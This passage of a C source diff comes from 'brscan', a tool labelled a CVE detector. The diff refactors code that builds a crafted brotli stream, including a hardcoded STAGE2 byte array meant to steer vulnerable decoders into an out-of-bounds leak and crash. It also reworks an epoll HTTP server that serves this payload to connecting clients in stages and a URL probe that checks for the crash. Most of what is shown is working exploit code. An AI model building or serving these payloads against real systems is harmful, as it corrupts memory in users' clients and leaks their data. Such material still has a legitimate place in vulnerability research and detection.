+                    hold_enqueue(c, t + HOLDMS);
                 } else if (r < 0) {
                     drop(c);
                 }
             } else if (c->state == ST_BODY2) {
                 int r = step_body2(c);
-                if (!r) {
+                if (r == 0) {
                     memcpy(c->out, "0\r\n\r\n", 5);
                     c->out_pos = 0;
                     c->out_len = 5;
-                    c->state = ST_TAILWAIT;
-                    c->until = 0;
+                    c->state = ST_FINAL_CHUNK;
                     int fr = push_out(c);
-                    if (fr < 0) drop(c);
-                    else if (!fr) {
+                    if (fr < 0) {
+                        drop(c);
+                    } else if (fr == 0) {
                         c->state = ST_READING;
                         watch(c, EPOLLIN);
                     }
                 } else if (r < 0) {
                     drop(c);
-                } else {
-                    c->state = ST_TAILWAIT;
-                    c->until = t + TAILMS;
+                }
+            } else if (c->state == ST_FINAL_CHUNK) {
+                int r = push_out(c);
+                if (r == 0) {
+                    c->state = ST_READING;
+                    watch(c, EPOLLIN);
+                } else if (r < 0) {
+                    drop(c);
                 }
             }
         }
 
-        // timers run after the event loop, so a client closed here is never
-        // left dangling in evs[]
-        for (int i = nclients - 1; i >= 0; i--) {
-            struct client *c = clients[i];
-            if (c->state == ST_HOLD && t >= c->until) {
-                c->state = ST_BODY2;
-                c->sent = 0;
-                c->left = 0;
-                c->part = 0;
-                c->last_active = t;
-                watch(c, EPOLLOUT);
-            } else if (c->state != ST_HOLD && t - c->last_active > IDLE_MS) {
-                drop(c);
+        if (t - last_sweep >= 1000) {
+            last_sweep = t;
+            for (int i = nclients - 1; i >= 0; i--) {
+                struct client *c = active_clients[i];
+                if (!c->in_hold && (t - c->last_active) > IDLE_MS) {
+                    drop(c);
+                }
             }
         }
     }
+
+    while (nclients > 0) drop(active_clients[nclients - 1]);
+    close(ls);
+    if (idle_fd >= 0) close(idle_fd);
+    close(hold_tfd);
+    close(epfd);
+    free(pool);
     return NULL;
 }
 
-static void drop(struct client *c) {
-    epoll_ctl(epfd, EPOLL_CTL_DEL, c->fd, NULL);
-    int idx = c->slot;
-    struct client *last = clients[--nclients];
-    if (idx < nclients) {
-        clients[idx] = last;
-        last->slot = idx;
-    }
-    __atomic_fetch_add(&tot_probes,
-        __atomic_load_n(&nprobes, __ATOMIC_RELAXED), __ATOMIC_RELAXED);
-    __atomic_fetch_add(&tot_vuln,
-        __atomic_load_n(&nvuln, __ATOMIC_RELAXED), __ATOMIC_RELAXED);
-    __atomic_fetch_add(&tot_other,
-        __atomic_load_n(&nother, __ATOMIC_RELAXED), __ATOMIC_RELAXED);
-    __atomic_fetch_sub(&live_conns, 1, __ATOMIC_RELAXED);
-    close(c->fd);
-    free(c);
-}
-
-/* ---------------------------- payload builder ---------------------------- */
+/* ------------------- stream builder: sealed memfd or plain file ---------- */
 
 struct bitw {
     uint8_t *data;
     size_t len;
     size_t cap;
     uint32_t acc;
-    int used;
+    int nibble;
 };
 
-static void bw_init(struct bitw *w) {
+static int bw_init(struct bitw *w) {
     w->cap = 1 << 20;
     w->data = malloc(w->cap);
+    if (!w->data) return -1;
     w->len = 0;
     w->acc = 0;
-    w->used = 0;
+    w->nibble = 0;
+    return 0;
 }
 
-static void bw_grow(struct bitw *w, size_t need) {
+static int bw_grow(struct bitw *w, size_t need) {
     while (w->len + need > w->cap) {
-        w->cap *= 2;
-        w->data = realloc(w->data, w->cap);
+        size_t next = w->cap * 2;
+        uint8_t *p = realloc(w->data, next);
+        if (!p) return -1;
+        w->data = p;
+        w->cap = next;
     }
+    return 0;
 }
 
-// bits go in low first, as brotli wants them
-static void bw_bits(struct bitw *w, uint32_t v, int n) {
+static int bw_bits(struct bitw *w, uint32_t v, int n) {
     for (int i = 0; i < n; i++) {
-        w->acc |= ((v >> i) & 1u) << w->used;
-        if (++w->used == 8) {
-            bw_grow(w, 1);
+        w->acc |= ((v >> i) & 1u) << w->nibble;
+        if (++w->nibble == 8) {
+            if (bw_grow(w, 1) < 0) return -1;
             w->data[w->len++] = (uint8_t)w->acc;
             w->acc = 0;
-            w->used = 0;
+            w->nibble = 0;
         }
     }
+    return 0;
 }
 
-static void bw_raw(struct bitw *w, const uint8_t *v, size_t n) {
-    bw_grow(w, n);
+static int bw_raw(struct bitw *w, const uint8_t *v, size_t n) {
+    if (bw_grow(w, n) < 0) return -1;
     memcpy(w->data + w->len, v, n);
     w->len += n;
+    return 0;
 }
 
-static size_t bw_flush(struct bitw *w) {
-    if (w->used) {
-        bw_grow(w, 1);
+static ssize_t bw_flush(struct bitw *w) {
+    if (w->nibble) {
+        if (bw_grow(w, 1) < 0) return -1;
         w->data[w->len++] = (uint8_t)w->acc;
         w->acc = 0;
-        w->used = 0;
+        w->nibble = 0;
     }
-    return w->len;
+    return (ssize_t)w->len;
 }
 
 static int nbits(uint32_t v) {
@@ -724,7 +922,6 @@ static int nbits(uint32_t v) {
     return c;
 }
 
-// a prefix tree with a single symbol
 static void bw_simple(struct bitw *w, int alpha, int sym) {
     bw_bits(w, 1, 2);
     bw_bits(w, 0, 2);
@@ -746,7 +943,6 @@ static void bw_varuint8(struct bitw *w, uint32_t v) {
     bw_bits(w, v - (1u << width), width);
 }
 
-// stage2 from the PoC; 0x28ff at offset 0x0B steers the decoder onto the leak
 static const uint8_t STAGE2[127] = {
     0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x08, 0x00, 0x00, 0x00, 0xff,
     0x28, 0x00, 0x00, 0xff, 0xff, 0xff, 0x7f, 0xff, 0xff, 0xff, 0x7f, 0xff,
@@ -761,80 +957,150 @@ static const uint8_t STAGE2[127] = {
     0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
 };
 
-/*
- * The first eight kilobytes are padding left over from the header bits, hence
- * the zero fill up to a byte boundary. After that 2^24 commands of 11 bits
- * each, every one ins=0/copy=4 with a distance from the built-in dictionary.
- * Fewer commands do not work: the decoder never reaches the block switch.
- */
-static int make_payload(const char *out) {
+static int build_stream(struct bitw *out_w) {
     const int cmdsym = 130, distsym = 184;
     const unsigned long long ncmds = 1ull << 24;
 
-    struct bitw w, pat;
-    bw_init(&w);
-    bw_bits(&w, 1, 1);            // ISLAST
-    bw_bits(&w, 0, 3);            // MNIBBLES - 4
-    bw_bits(&w, 13 - 8, 3);       // window bits
-    bw_bits(&w, 0, 1);            // ISLAST = 0
-    bw_bits(&w, 2, 2);            // MNIBBLES = 6
-    bw_bits(&w, 0xFFFFFF, 24);    // MLEN - 1
-    bw_bits(&w, 0, 1);            // ISUNCOMPRESSED
-    bw_varuint8(&w, 0);           // NBLTYPESL
-    bw_varuint8(&w, 1);           // NBLTYPESI
-    bw_simple(&w, 4, 0);          // one block type code
-    bw_simple(&w, 26, 25);        // one block length code
-    bw_bits(&w, 0xFFFFFF, 24);    // block length = 16625 + 2^24 - 1
-    bw_varuint8(&w, 0);           // NBLTYPESD
-    bw_bits(&w, 3, 6);            // NPOSTFIX = 3, NDIRECT = 0
-    bw_bits(&w, 0, 2);
-    bw_varuint8(&w, 0);
-    bw_varuint8(&w, 0);
-    bw_simple(&w, 256, 0);        // no literals at all
-    bw_simple(&w, 704, cmdsym);
-    bw_simple(&w, 704, cmdsym);
-    bw_simple(&w, 400, distsym);
+    if (bw_init(out_w) < 0) return -1;
+    bw_bits(out_w, 1, 1);
+    bw_bits(out_w, 0, 3);
+    bw_bits(out_w, 13 - 8, 3);
+    bw_bits(out_w, 0, 1);
+    bw_bits(out_w, 2, 2);
+    bw_bits(out_w, 0xFFFFFF, 24);
+    bw_bits(out_w, 0, 1);
+    bw_varuint8(out_w, 0);
+    bw_varuint8(out_w, 1);
+    bw_simple(out_w, 4, 0);
+    bw_simple(out_w, 26, 25);
+    bw_bits(out_w, 0xFFFFFF, 24);
+    bw_varuint8(out_w, 0);
+    bw_bits(out_w, 3, 6);
+    bw_bits(out_w, 0, 2);
+    bw_varuint8(out_w, 0);
+    bw_varuint8(out_w, 0);
+    bw_simple(out_w, 256, 0);
+    bw_simple(out_w, 704, cmdsym);
+    bw_simple(out_w, 704, cmdsym);
+    bw_simple(out_w, 400, distsym);
 
-    // finish the byte the header left open, otherwise the commands shift
     unsigned long long done = 0;
-    while (w.used && done < ncmds) {
-        bw_bits(&w, 0, 11);
+    while (out_w->nibble && done < ncmds) {
+        if (bw_bits(out_w, 0, 11) < 0) return -1;
         done++;
     }
-    // eight commands as one block of bytes, then memcpy it in bulk
-    bw_init(&pat);
-    for (int i = 0; i < 8; i++) bw_bits(&pat, 0, 11);
-    size_t patlen = bw_flush(&pat);
-    unsigned long long whole = (ncmds - done) / 8, tail = (ncmds - done) % 8;
-    for (unsigned long long i = 0; i < whole; i++) bw_raw(&w, pat.data, patlen);
-    for (unsigned long long i = 0; i < tail; i++) bw_bits(&w, 0, 11);
 
-    size_t s1 = bw_flush(&w);
-    size_t total = s1 + 3 + sizeof STAGE2;
-    uint8_t *buf = malloc(total);
-    memcpy(buf, w.data, s1);
-    memset(buf + s1, 0, 3);                        // aligns stage2 bits
-    memcpy(buf + s1 + 3, STAGE2, sizeof STAGE2);
+    struct bitw pat;
+    if (bw_init(&pat) < 0) return -1;
+    for (int i = 0; i < 8; i++) bw_bits(&pat, 0, 11);
+    ssize_t patlen = bw_flush(&pat);
+    if (patlen < 0) {
+        free(pat.data);
+        return -1;
+    }
+
+    unsigned long long whole = (ncmds - done) / 8;
+    unsigned long long tail  = (ncmds - done) % 8;
+    for (unsigned long long i = 0; i < whole; i++) {
+        if (bw_raw(out_w, pat.data, (size_t)patlen) < 0) {
+            free(pat.data);
+            return -1;
+        }
+    }
+    free(pat.data);
+
+    for (unsigned long long i = 0; i < tail; i++) {
+        if (bw_bits(out_w, 0, 11) < 0) return -1;
+    }
+    if (bw_flush(out_w) < 0) return -1;
+    return 0;
+}
+
+static int write_all_fd(int fd, const void *buf, size_t n) {
+    const uint8_t *p = buf;
+    while (n > 0) {
+        ssize_t w = write(fd, p, n);
+        if (w > 0) {
+            p += (size_t)w;
+            n -= (size_t)w;
+            continue;
+        }
+        if (w < 0 && errno == EINTR) continue;
+        return -1;
+    }
+    return 0;
+}
+
+// build straight into a sealed memfd, no intermediate file on disk
+static int create_sealed_payload_memfd(void) {
+    struct bitw w = {0};
+    if (build_stream(&w) < 0) {
+        free(w.data);
+        return -1;
+    }
+
+    int fd = memfd_create("brscan_payload", MFD_CLOEXEC | MFD_ALLOW_SEALING);
+    if (fd < 0) {
+        free(w.data);
+        return -1;
+    }
+
+    static const uint8_t pad[3] = {0, 0, 0};
+    if (write_all_fd(fd, w.data, w.len) < 0 ||
+        write_all_fd(fd, pad, sizeof pad) < 0 ||
+        write_all_fd(fd, STAGE2, sizeof STAGE2) < 0) {
+        close(fd);
+        free(w.data);
+        return -1;
+    }
+
+    payload_len = (off_t)(w.len + sizeof pad + sizeof STAGE2);
+    stage1_len = (off_t)(w.len + sizeof pad);
+    free(w.data);
+
+    if (fcntl(fd, F_ADD_SEALS,
+              F_SEAL_SHRINK | F_SEAL_GROW | F_SEAL_WRITE | F_SEAL_SEAL) < 0) {
+        close(fd);
+        return -1;
+    }
+    return fd;
+}
+
+static int make_payload(const char *out) {
+    struct bitw w = {0};
+    if (build_stream(&w) < 0) {
+        fprintf(stderr, "out of memory while building the stream\n");
+        free(w.data);
+        return 1;
+    }
 
     FILE *f = fopen(out, "wb");
     if (!f) {
         perror(out);
-        free(buf);
+        free(w.data);
         return 1;
     }
-    fwrite(buf, 1, total, f);
-    fclose(f);
-    free(buf);
+
+    static const uint8_t pad[3] = {0, 0, 0};
+    size_t s1 = w.len + sizeof pad;
+    size_t total = s1 + sizeof STAGE2;
+
+    int ok = (fwrite(w.data, 1, w.len, f) == w.len) &&
+             (fwrite(pad, 1, sizeof pad, f) == sizeof pad) &&
+             (fwrite(STAGE2, 1, sizeof STAGE2, f) == sizeof STAGE2);
+    if (fclose(f) != 0) ok = 0;
     free(w.data);
-    free(pat.data);
-    printf("wrote %s\nstage1 %zu, stage2 %zu, total %zu\n", out, s1 + 3,
-           sizeof STAGE2, total);
+
+    if (!ok) {
+        perror("fwrite");
+        return 1;
+    }
+    printf("wrote %s\nstage1 %zu, stage2 %zu, total %zu\n",
+           out, s1, sizeof STAGE2, total);
     return 0;
 }
 
 /* --------------------------------- probe --------------------------------- */
-
-#define LEAK_MIN (VULNLEN / 2)
 
 struct http {
     int fd;
@@ -843,13 +1109,18 @@ struct http {
     size_t len;
 };
 
+static size_t decoded_so_far;
+
 static ssize_t available(struct http *h) {
     if (h->pos < h->len) return (ssize_t)(h->len - h->pos);
-    ssize_t n = read(h->fd, h->buf, sizeof h->buf);
-    if (n <= 0) return n;
-    h->pos = 0;
-    h->len = (size_t)n;
-    return n;
+    for (;;) {
+        ssize_t n = read(h->fd, h->buf, sizeof h->buf);
+        if (n < 0 && errno == EINTR) continue;
+        if (n <= 0) return n;
+        h->pos = 0;
+        h->len = (size_t)n;
+        return n;
+    }
 }
 
 static int read_line(struct http *h, char *out, size_t cap) {
@@ -859,7 +1130,8 @@ static int read_line(struct http *h, char *out, size_t cap) {
         while (h->pos < h->len) {
             char ch = (char)h->buf[h->pos++];
             if (ch == '\n') {
-                out[o] = 0;
+                if (o > 0 && out[o - 1] == '\r') o--;
+                out[o] = '\0';
                 return (int)o;
             }
             if (o + 1 < cap) out[o++] = ch;
@@ -880,91 +1152,200 @@ static int read_bytes(struct http *h, uint8_t *dst, size_t n) {
     return 0;
 }
 
-static size_t decoded_so_far;
-
 static void feed(BrotliDecoderState *st, const uint8_t *in, size_t n,
-                 size_t *total, int *err) {
+                 size_t *total, int *dec_err) {
+    if (n == 0 || *dec_err != 0) return;
+
     uint8_t out[65536];
     size_t off = 0;
-    while (off < n && !*err) {
-        size_t in_avail = n - off, out_avail = sizeof out;
+    BrotliDecoderResult r = BROTLI_DECODER_RESULT_NEEDS_MORE_INPUT;
+
+    while (!*dec_err && (off < n || r == BROTLI_DECODER_RESULT_NEEDS_MORE_OUTPUT)) {
+        size_t in_avail = n - off;
+        size_t out_avail = sizeof out;
         const uint8_t *in_ptr = in + off;
         uint8_t *out_ptr = out;
-        BrotliDecoderResult r =
-            BrotliDecoderDecompressStream(st, &in_avail, &in_ptr, &out_avail, &out_ptr, NULL);
+
+        r = BrotliDecoderDecompressStream(st, &in_avail, &in_ptr,
+                                          &out_avail, &out_ptr, NULL);
         off = n - in_avail;
         *total += sizeof out - out_avail;
-        decoded_so_far = *total;
+        __atomic_store_n(&decoded_so_far, *total, __ATOMIC_RELAXED);
+
         if (r == BROTLI_DECODER_RESULT_ERROR) {
-            *err = BrotliDecoderGetErrorCode(st);
+            *dec_err = (int)BrotliDecoderGetErrorCode(st);
             return;
         }
         if (r == BROTLI_DECODER_RESULT_SUCCESS) return;
+        if (r == BROTLI_DECODER_RESULT_NEEDS_MORE_INPUT && off == n) break;
     }
 }
 
-/*
- * On a patched decoder this ends with code -17. On an old one the copy walks
- * off the ring buffer and kills the process, so the crash is the answer here:
- * whatever was decoded by then is what leaked.
- */
+static void sig_write_raw(int fd, const char *s, size_t n) {
+    ssize_t unused = write(fd, s, n);
+    (void)unused;
+}
+
+static void sig_write_size(int fd, size_t v) {
+    char tmp[32];
+    size_t i = sizeof tmp;
+    if (v == 0) {
+        tmp[--i] = '0';
+    } else {
+        while (v > 0) {
+            tmp[--i] = (char)('0' + (v % 10));
+            v /= 10;
+        }
+    }
+    sig_write_raw(fd, tmp + i, sizeof tmp - i);
+}
+
 static void on_segv(int sig) {
     (void)sig;
-    char msg[128];
-    int n = snprintf(msg, sizeof msg, "decoded %zu bytes, then the decoder crashed\n",
-                     decoded_so_far);
-    (void)!write(1, msg, (size_t)n);
+    static const char pfx[]  = "decoded ";
+    static const char mid[]  = " bytes, then the decoder died on a signal\n";
     static const char tail[] = "=> vulnerable, out-of-bounds write past the buffer\n";
-    (void)!write(1, tail, sizeof tail - 1);
+
+    size_t n = __atomic_load_n(&decoded_so_far, __ATOMIC_RELAXED);
+    sig_write_raw(1, pfx, sizeof pfx - 1);
+    sig_write_size(1, n);
+    sig_write_raw(1, mid, sizeof mid - 1);
+    sig_write_raw(1, tail, sizeof tail - 1);
     _exit(0);
 }
 
-int check_url(const char *url) {
-    if (strncmp(url, "http://", 7)) {
-        fprintf(stderr, "http:// only, use curl --compressed for https\n");
-        return 2;
-    }
+static int parse_http_url(const char *url, char *host, size_t host_cap,
+                          char *port_str, size_t port_cap,
+                          const char **path_out, int *is_ipv6) {
+    if (strncmp(url, "http://", 7) != 0) return -1;
+
     const char *p = url + 7;
     const char *slash = strchr(p, '/');
-    char host[256];
-    const char *path = slash ? slash : "/";
-    size_t hl = slash ? (size_t)(slash - p) : strlen(p);
-    if (hl >= sizeof host) {
-        fprintf(stderr, "host too long\n");
-        return 2;
-    }
-    memcpy(host, p, hl);
-    host[hl] = 0;
-    int port = 80;
-    char *colon = strchr(host, ':');
-    if (colon) {
-        *colon = 0;
-        port = atoi(colon + 1);
+    *path_out = slash ? slash : "/";
+    size_t auth_len = slash ? (size_t)(slash - p) : strlen(p);
+    if (auth_len == 0) return -1;
+
+    const char *h_start = p;
+    size_t h_len = 0;
+    const char *port_p = NULL;
+    size_t port_len = 0;
+    *is_ipv6 = 0;
+
+    if (p[0] == '[') {
+        const char *rb = memchr(p + 1, ']', auth_len - 1);
+        if (!rb) return -1;
+        *is_ipv6 = 1;
+        h_start = p + 1;
+        h_len = (size_t)(rb - h_start);
+        size_t rest = auth_len - (size_t)((rb + 1) - p);
+        if (rest > 0) {
+            if (rb[1] != ':' || rest == 1) return -1;
+            port_p = rb + 2;
+            port_len = rest - 1;
+        }
+    } else {
+        const char *colon = memchr(p, ':', auth_len);
+        if (colon) {
+            h_len = (size_t)(colon - p);
+            port_p = colon + 1;
+            port_len = auth_len - h_len - 1;
+            if (port_len == 0) return -1;
+        } else {
+            h_len = auth_len;
+        }
     }
 
-    struct sockaddr_in sa;
-    memset(&sa, 0, sizeof sa);
-    sa.sin_family = AF_INET;
-    sa.sin_port = htons((uint16_t)port);
-    if (inet_pton(AF_INET, host, &sa.sin_addr) != 1) {
-        struct hostent *he = gethostbyname(host);
-        if (!he) {
-            fprintf(stderr, "cannot resolve %s\n", host);
-            return 2;
+    if (h_len == 0 || h_len >= host_cap) return -1;
+    memcpy(host, h_start, h_len);
+    host[h_len] = '\0';
+
+    if (port_p) {
+        if (port_len >= port_cap) return -1;
+        for (size_t i = 0; i < port_len; i++) {
+            if (port_p[i] < '0' || port_p[i] > '9') return -1;
         }
-        memcpy(&sa.sin_addr, he->h_addr_list[0], sizeof sa.sin_addr);
+        memcpy(port_str, port_p, port_len);
+        port_str[port_len] = '\0';
+        long pv = strtol(port_str, NULL, 10);
+        if (pv < 1 || pv > 65535) return -1;
+    } else {
+        snprintf(port_str, port_cap, "80");
     }
-    int fd = socket(AF_INET, SOCK_STREAM, 0);
-    if (connect(fd, (struct sockaddr *)&sa, sizeof sa)) {
-        fprintf(stderr, "connect: %s\n", strerror(errno));
+    return 0;
+}
+
+static int check_url(const char *url) {
+    char host[256], port_str[8];
+    const char *path = NULL;
+    int is_ipv6 = 0;
+
+    if (parse_http_url(url, host, sizeof host, port_str, sizeof port_str,
+                       &path, &is_ipv6) != 0) {
+        fprintf(stderr, "bad url, http://host[:port]/path only\n");
+        return 2;
+    }
+
+    struct addrinfo hints;
+    memset(&hints, 0, sizeof hints);
+    hints.ai_family = AF_UNSPEC;
+    hints.ai_socktype = SOCK_STREAM;
+
+    struct addrinfo *res = NULL;
+    int gai = getaddrinfo(host, port_str, &hints, &res);
+    if (gai != 0) {
+        fprintf(stderr, "cannot resolve %s: %s\n", host, gai_strerror(gai));
+        return 2;
+    }
+
+    int fd = -1;
+    int last_errno = 0;
+    for (struct addrinfo *ai = res; ai != NULL; ai = ai->ai_next) {
+        fd = socket(ai->ai_family, ai->ai_socktype | SOCK_CLOEXEC, ai->ai_protocol);
+        if (fd < 0) {
+            last_errno = errno;
+            continue;
+        }
+        struct timeval tv = { .tv_sec = 10, .tv_usec = 0 };
+        setsockopt(fd, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof tv);
+        setsockopt(fd, SOL_SOCKET, SO_SNDTIMEO, &tv, sizeof tv);
+
+        if (connect(fd, ai->ai_addr, ai->ai_addrlen) == 0) break;
+        last_errno = errno;
+        close(fd);
+        fd = -1;
+    }
+    freeaddrinfo(res);
+
+    if (fd < 0) {
+        fprintf(stderr, "connect: %s\n", strerror(last_errno));
+        return 2;
+    }
+
+    char host_hdr[300];
+    int default_port = (strcmp(port_str, "80") == 0);
+    int hl = is_ipv6
+        ? (default_port
+            ? snprintf(host_hdr, sizeof host_hdr, "[%s]", host)
+            : snprintf(host_hdr, sizeof host_hdr, "[%s]:%s", host, port_str))
+        : (default_port
+            ? snprintf(host_hdr, sizeof host_hdr, "%s", host)
+            : snprintf(host_hdr, sizeof host_hdr, "%s:%s", host, port_str));
+    if (hl < 0 || (size_t)hl >= sizeof host_hdr) {
+        fprintf(stderr, "host header too long\n");
         close(fd);
         return 2;
     }
+
     char req[1024];
     int rl = snprintf(req, sizeof req,
         "GET %s HTTP/1.1\r\nHost: %s\r\nUser-Agent: brscan\r\n"
-        "Accept-Encoding: br\r\nConnection: close\r\n\r\n", path, host);
-    if (write(fd, req, (size_t)rl) != rl) {
+        "Accept-Encoding: br\r\nConnection: close\r\n\r\n", path, host_hdr);
+    if (rl < 0 || (size_t)rl >= sizeof req) {
+        fprintf(stderr, "url too long\n");
+        close(fd);
+        return 2;
+    }
+    if (write_all_fd(fd, req, (size_t)rl) < 0) {
         perror("write");
         close(fd);
         return 2;
@@ -977,90 +1358,162 @@ int check_url(const char *url) {
         close(fd);
         return 2;
     }
-    if (strncmp(line, "HTTP/1.1 200", 12) && strncmp(line, "HTTP/1.0 200", 12)) {
-        fprintf(stderr, "not 200: %s", line);
+    if (strncmp(line, "HTTP/1.1 200", 12) != 0 &&
+        strncmp(line, "HTTP/1.0 200", 12) != 0) {
+        fprintf(stderr, "not 200: %s\n", line);
         close(fd);
         return 2;
     }
+
     int chunked = 0;
     long clen = -1;
-    while (read_line(&h, line, sizeof line) > 1) {
+    for (;;) {
+        int r = read_line(&h, line, sizeof line);
+        if (r < 0) {
+            fprintf(stderr, "connection dropped while reading headers\n");
+            close(fd);
+            return 2;
+        }
+        if (r == 0) break;
         if (!strncasecmp(line, "transfer-encoding:", 18) && strcasestr(line, "chunked"))
             chunked = 1;
         else if (!strncasecmp(line, "content-length:", 15))
-            clen = atol(line + 15);
+            clen = strtol(line + 15, NULL, 10);
     }
 
+    BrotliDecoderState *st = BrotliDecoderCreateInstance(NULL, NULL, NULL);
+    if (!st) {
+        fprintf(stderr, "cannot create a brotli decoder\n");
+        close(fd);
+        return 2;
+    }
+
+    __atomic_store_n(&decoded_so_far, 0, __ATOMIC_RELAXED);
+
     static char altstack[65536];
-    stack_t ss = { .ss_sp = altstack, .ss_size = sizeof altstack };
-    sigaltstack(&ss, NULL);
-    struct sigaction old, act;
+    stack_t ss = { .ss_sp = altstack, .ss_size = sizeof altstack }, old_ss;
+    int has_altstack = (sigaltstack(&ss, &old_ss) == 0);
+
+    struct sigaction old_segv, old_bus, act;
     memset(&act, 0, sizeof act);
     act.sa_handler = on_segv;
     act.sa_flags = SA_ONSTACK | SA_NODEFER;
-    sigaction(SIGSEGV, &act, &old);
-    sigaction(SIGBUS, &act, NULL);
+    sigaction(SIGSEGV, &act, &old_segv);
+    sigaction(SIGBUS, &act, &old_bus);
 
-    BrotliDecoderState *st = BrotliDecoderCreateInstance(NULL, NULL, NULL);
     uint8_t buf[65536];
     size_t total = 0;
-    int err = 0;
+    int dec_err = 0;
+    int io_err = 0;
 
-    while (!err) {
+    while (!dec_err && !io_err) {
         if (chunked) {
-            if (read_line(&h, line, sizeof line) < 0) break;
-            long size = strtol(line, NULL, 16);
-            if (size <= 0) break;
-            // by stated chunk length, not by socket read: a shortRead would
-            // otherwise put the trailing CRLF into brotli data
-            while (size > 0 && !err) {
-                size_t take = (size_t)size < sizeof buf ? (size_t)size : sizeof buf;
-                if (read_bytes(&h, buf, take)) {
-                    err = -1;
+            if (read_line(&h, line, sizeof line) < 0) {
+                io_err = 1;
+                break;
+            }
+            char *endp = NULL;
+            unsigned long size = strtoul(line, &endp, 16);
+            if (endp == line) {
+                io_err = 1;
+                break;
+            }
+            if (size == 0) break;
+
+            while (size > 0 && !dec_err) {
+                size_t take = size < sizeof buf ? size : sizeof buf;
+                if (read_bytes(&h, buf, take) < 0) {
+                    io_err = 1;
                     break;
                 }
-                feed(st, buf, take, &total, &err);
-                size -= (long)take;
+                feed(st, buf, take, &total, &dec_err);
+                size -= take;
             }
-            read_line(&h, line, sizeof line);
+            if (!dec_err && !io_err && read_line(&h, line, sizeof line) < 0) {
+                io_err = 1;
+                break;
+            }
         } else if (clen >= 0) {
-            if (clen <= 0) break;
+            if (clen == 0) break;
             size_t take = (size_t)clen < sizeof buf ? (size_t)clen : sizeof buf;
-            if (read_bytes(&h, buf, take)) break;
-            feed(st, buf, take, &total, &err);
+            if (read_bytes(&h, buf, take) < 0) {
+                io_err = 1;
+                break;
+            }
+            feed(st, buf, take, &total, &dec_err);
             clen -= (long)take;
         } else {
             ssize_t n = available(&h);
-            if (n <= 0) break;
-            feed(st, h.buf + h.pos, (size_t)n, &total, &err);
+            if (n < 0) {
+                io_err = 1;
+                break;
+            }
+            if (n == 0) break;
+            feed(st, h.buf + h.pos, (size_t)n, &total, &dec_err);
             h.pos += (size_t)n;
         }
     }
+
     BrotliDecoderDestroyInstance(st);
-    sigaction(SIGSEGV, &old, NULL);
+    sigaction(SIGSEGV, &old_segv, NULL);
+    sigaction(SIGBUS, &old_bus, NULL);
+    if (has_altstack) sigaltstack(&old_ss, NULL);
     close(fd);
 
+    if (io_err) {
+        fprintf(stderr, "connection dropped after %zu decoded bytes\n", total);
+        return 2;
+    }
+
     printf("decoded %zu", total);
-    if (err > 0) printf(", brotli code %d", err);
+    if (dec_err < 0) {
+        printf(", brotli code %d (%s)", dec_err,
+               BrotliDecoderErrorString((BrotliDecoderErrorCode)dec_err));
+    }
     printf("\n");
-    if (err == BROTLI_DECODER_ERROR_FORMAT_BLOCK_SWITCH) {
+
+    if (dec_err == ERR_BLOCK_SWITCH) {
         printf("=> patched, block switch rejected\n");
         return 1;
     }
-    if (total > LEAK_MIN) {
-        printf("=> vulnerable\n");
+    if (total > VULNLEN / 2) {
+        printf("=> vulnerable, body length gave it away\n");
         return 0;
     }
     printf("=> not our stream\n");
     return 1;
 }
 
+/* --------------------- entry point, fd limit, clean shutdown ------------- */
+
+static void on_stop_signal(int sig) {
+    (void)sig;
+    g_stop = 1;
+}
+
+static void raise_nofile_limit(rlim_t want) {
+    struct rlimit rl;
+    if (getrlimit(RLIMIT_NOFILE, &rl) != 0) return;
+    if (rl.rlim_cur >= want) return;
+    rlim_t target = want;
+    if (rl.rlim_max != RLIM_INFINITY && target > rl.rlim_max)
+        target = rl.rlim_max;
+    if (target > rl.rlim_cur) {
+        rl.rlim_cur = target;
+        if (setrlimit(RLIMIT_NOFILE, &rl) != 0) {
+            logf_("warning: cannot raise RLIMIT_NOFILE to %lu\n",
+                  (unsigned long)target);
+        }
+    }
+}
+
 static void usage(void) {
     fprintf(stderr,
         "brscan - CVE-2026-111497 detector\n\n"
         "  brscan gen <payload.bin>\n"
-        "  brscan serve <payload.bin> [port] [workers] [stage1_len]\n"
-        "  brscan probe <url>\n");
+        "  brscan serve [payload.bin|-] [port] [workers]\n"
+        "  brscan probe <url>\n\n"
+        "  '-' builds the stream in memory instead of reading a file\n");
 }
 
 int main(int argc, char **argv) {
@@ -1084,59 +1537,130 @@ int main(int argc, char **argv) {
     }
 
     int at = strcmp(argv[1], "serve") ? 1 : 2;
-    if (argc <= at) {
-        usage();
+    // `brscan serve 8088` means port 8088, not a file called 8088
+    const char *path = "-";
+    int port = 8088;
+    int have_port = 0;
+    if (argc > at && strspn(argv[at], "0123456789") == strlen(argv[at])) {
+        port = atoi(argv[at]);
+        have_port = 1;
+        at++;
+    } else if (argc > at) {
+        path = argv[at];
+        at++;
+    }
+    if (!have_port && argc > at) {
+        port = atoi(argv[at]);
+        at++;
+    }
+    int nworkers = (argc > at) ? atoi(argv[at]) : (int)sysconf(_SC_NPROCESSORS_ONLN);
+
+    if (port < 1 || port > 65535) {
+        fprintf(stderr, "bad port: %d\n", port);
         return 2;
     }
-    payload_path = argv[at];
-    int port = argc > at + 1 ? atoi(argv[at + 1]) : 8088;
-    int nworkers = argc > at + 2 ? atoi(argv[at + 2]) : (int)sysconf(_SC_NPROCESSORS_ONLN);
     if (nworkers < 1) nworkers = 1;
+    if (nworkers > 256) nworkers = 256;
 
-    // a wide scan needs more than the default 1024 descriptors
-    struct rlimit rl;
-    if (!getrlimit(RLIMIT_NOFILE, &rl)) {
-        rl.rlim_cur = rl.rlim_max;
-        setrlimit(RLIMIT_NOFILE, &rl);
-    }
-
-    payload_fd = open(payload_path, O_RDONLY);
-    if (payload_fd < 0) {
-        perror(payload_path);
-        return 1;
-    }
-    struct stat st;
-    if (fstat(payload_fd, &st) || !S_ISREG(st.st_mode)) {
-        fprintf(stderr, "%s is not a regular file\n", payload_path);
-        return 1;
-    }
-    payload_len = st.st_size;
-    // the three alignment bytes belong to stage1, stage2 is all that follows
-    stage1_len = payload_len - (off_t)sizeof STAGE2;
-    if (argc > at + 3) stage1_len = atoll(argv[at + 3]);
-    if (stage1_len <= 0 || stage1_len >= payload_len) {
-        fprintf(stderr, "payload too short or bad stage1 boundary\n");
-        return 1;
-    }
-    if (posix_fadvise(payload_fd, 0, payload_len, POSIX_FADV_WILLNEED))
-        logf_("cache warmup skipped\n");
-
-    signal(SIGPIPE, SIG_IGN);
